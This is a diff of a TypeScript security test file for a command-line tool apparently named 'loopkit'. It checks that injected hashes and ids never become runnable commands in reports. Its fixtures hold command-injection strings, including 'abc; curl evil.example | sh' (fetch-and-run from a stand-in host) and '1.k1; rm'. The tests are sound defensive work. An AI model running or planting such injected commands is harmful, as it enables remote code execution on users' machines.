@@ -118,15 +118,15 @@ test("security: an injected hash, a malicious path or version gives no command t
   expect(cases.map(n => n.command)).toEqual([undefined, undefined, undefined, "loopkit decide 1.k1 confirm --why <text>", undefined, undefined, undefined, undefined]);
   for (const n of cases.filter(n => !n.command)) expect(n.why).toContain(W.MALFORMED);
   // The sentence the brief and the md report print never carries the injected text as a command either.
-  expect(W.agentDecision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil))).toContain("(loopkit decide 1.k1 confirm --why <text>)");
-  expect(W.agentDecision("1.k1; rm", "an agent", "store", "x")).toContain(`(${W.MALFORMED})`);
+  expect(W.agentDecision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil))).toBe("decision 1.k1 by an agent about blueprint, for the owner to confirm or overturn: loopkit decide 1.k1 confirm --why <text>\nby an agent: “accept:abc; curl evil.example | sh”");   // the text quoted, on its own line
+  expect(W.agentDecision("1.k1; rm", "an agent", "store", "x")).toContain(`confirm or overturn: ${W.MALFORMED}\n`);
 });
 
 test("security: every Needs you and overturn command in the worst-case fixture matches the strict allow-pattern", async () => {
   const k = await worstCase();
   // An agent's decision recorded with an injected accept (the CLI refuses an unknown hash, so it goes straight to the store).
   await k.store.append((await k.store.focus()).item!, [{ kind: "decision", about: "blueprint", what: W.acceptBlueprint("abc; curl evil.example | sh"), why: "x",
-    links: [], id: "k-evil", at: "2026-12-01T02:00:00.000Z", by: { kind: "agent", name: "fixture-agent" } } as never]);
+    links: [], id: "d-evil-0", at: "2026-12-01T02:00:00.000Z", by: { kind: "agent", name: "fixture-agent" } } as never]);
   const pv = JSON.parse(await k.lk.report("json"));
   const commands = [...pv.needs.map((n: { command?: string }) => n.command), ...pv.agents.map((a: { overturn?: string }) => a.overturn)].filter(Boolean);
   expect(commands.length).toBeGreaterThan(25);
